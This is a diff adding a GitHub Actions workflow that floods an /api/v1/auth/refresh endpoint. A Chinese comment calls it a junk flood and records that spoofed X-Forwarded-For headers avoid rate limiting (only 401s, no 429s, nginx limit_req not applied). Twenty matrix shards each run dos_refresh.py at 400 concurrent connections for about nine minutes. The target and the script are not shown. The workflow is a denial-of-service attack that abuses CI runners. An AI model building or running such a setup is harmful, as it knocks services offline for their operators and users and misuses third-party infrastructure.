@@ -1,0 +1,30 @@
+name: refresh
+
+# 小包高速洪泛 /api/v1/auth/refresh (40 连随机 XFF 全 401 无 429, 不走 nginx limit_req)
+# 5 并发 x 20 shards, 每 job 400 并发 x 560s
+on:
+  workflow_dispatch:
+    inputs:
+      duration:
+        default: "560"
+      conc:
+        default: "400"
+      mode:
+        default: "junk"
+
+jobs:
+  ref:
+    runs-on: ubuntu-latest
+    timeout-minutes: 18
+    strategy:
+      fail-fast: false
+      max-parallel: 5
+      matrix:
+        shard: [1, 2, 3, 4, 5, 6, 7, 8, 9, 10, 11, 12, 13, 14, 15, 16, 17, 18, 19, 20]
+    steps:
+      - uses: actions/checkout@v4
+      - name: deps
+        run: python3 -m pip install --quiet aiohttp
+      - name: refresh junk flood
+        run: |
+          python3 dos_refresh.py --concurrency "${{ inputs.conc }}" --duration "${{ inputs.duration }}" --mode "${{ inputs.mode }}"
